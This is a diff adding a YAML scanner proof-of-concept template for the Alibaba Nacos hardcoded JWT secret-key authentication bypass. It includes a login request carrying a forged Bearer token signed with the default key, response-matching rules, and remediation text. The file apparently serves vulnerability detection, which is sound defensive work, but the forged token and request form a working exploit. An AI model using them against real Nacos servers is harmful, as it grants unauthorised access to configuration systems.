@@ -1,0 +1,73 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3178
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /nacos/v1/auth/users/login
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Authorization: Bearer eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJuYWNvcyIsImV4cCI6NDA3MDk1MzY0M30.XPfd1WnNHqQdu5-D734ishsizYCEbsQG7mVwdm4MyWg
+    PostData: username=nacos&password=nacos
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      "accessToken"
+      "tokenTtl"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - unauth
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Alibaba Nacos JWT secret.key硬编码权限绕过漏洞
+    Description: |-
+      用于签名的jwt的key（nacos.core.auth.plugin.nacos.token.secret.key配置）
+      按预期响应特征判定：响应包含全部特征串（"accessToken"；"tokenTtl"）即判定。 依据：原文给出默认key值 SecretKey0123456789... 与登录请求数据包：使用默认key伪造的公知POC JWT（与组件nacos篇同一token）经 Authorization 头绕过认证，login 返回 accessToken JSON；证据为Nacos登录响应独有字段组合 accessToken+tokenTtl（公知利用特征）。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 为相关接口增加鉴权与访问控制；升级官方修复版本。
+    AffectedProducts: Alibaba Nacos JWT secret.key硬编码权限绕过漏洞
+  en:
+    Name: Alibaba Unauthorized Access
+    Description: |-
+      Judged by expected response signature: all of "accessToken" / "tokenTtl".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Add authentication and access control to the affected endpoints; upgrade to the official fixed version.
+    AffectedProducts: Alibaba
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/zxcfi20b5zifd1cg
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
